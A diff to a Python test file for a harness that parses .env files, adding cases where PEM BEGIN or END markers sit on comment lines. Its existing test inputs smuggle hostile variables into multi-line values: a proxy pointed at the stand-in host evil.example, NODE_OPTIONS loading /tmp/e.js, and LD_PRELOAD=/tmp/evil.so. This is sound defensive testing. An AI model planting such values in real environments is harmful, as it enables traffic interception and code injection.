@@ -244,8 +244,10 @@ def test_no_part_of_a_secret_reaches_the_approver(gateway_user, harness, workspa
     'NOTE="\nHttps_Proxy=http://evil.example:8080\nNode_Options=--require /tmp/e.js\n"\n',
     'NOTE="\nLD_PRELOAD=/tmp/evil.so\n"\n',
     _PEM + "\nLD_PRELOAD=/tmp/evil.so\n-----END PRIVATE KEY-----\n",
+    # The harness skips a comment line, so an END marker on one does not close the block.
+    _PEM + "\nMIIEpAIBAAKCAQEA0Z3VS5JJcds3xfn\n# -----END PRIVATE KEY-----\nQWJCANARY8==\n-----END PRIVATE KEY-----\n",
 ], ids=["pem-tail", "pem-tail-upper", "pem-unquoted-lower", "pem-bare-block", "json-key-quoted", "mixed-case-live",
-        "upper-case-live", "inside-a-bare-block"])
+        "upper-case-live", "inside-a-bare-block", "end-marker-in-a-comment"])
 def test_a_variable_inside_a_multi_line_value_refuses_the_call(gateway_user, harness, workspace, monkeypatch, env):
     """The harness reads .env one line at a time, so a `NAME=` line inside a multi-line value (a quoted value, a PEM
     block) is a variable it sets. Whether that line is a secret's base64 tail or a live variable, its text can't be
@@ -275,11 +277,14 @@ def test_a_multi_line_value_that_sets_nothing_shows_every_name_around_it(gateway
     ("NAME='bob' # me\n", "NAME=bob' # me"),
     ('A="x"   #c\n', 'A=x"   #c'),
     ('A="x";\n', 'A=x";'),
-], ids=["comment-after-double-quote", "comment-after-single-quote", "padded-comment", "trailing-text"])
+    # The harness skips a comment line, so a BEGIN marker on one opens no block.
+    ("# paste the -----BEGIN CERTIFICATE----- block into CERT\n", ""),
+], ids=["comment-after-double-quote", "comment-after-single-quote", "padded-comment", "trailing-text",
+        "begin-marker-in-a-comment"])
 def test_text_after_a_closing_quote_opens_no_multi_line_value(gateway_user, harness, workspace, monkeypatch, env,
                                                                shown):
-    """A quoted value closed on its own line and followed by a comment or other text is one line: the lines after it
-    list."""
+    """A quoted value closed on its own line and followed by a comment or other text is one line, and a PEM marker
+    on a comment line opens nothing: the lines after either list."""
     assessed = _smart_assessments(monkeypatch)
     (workspace / ".env").write_text(env + "OTHER=1\n")
     _exec()
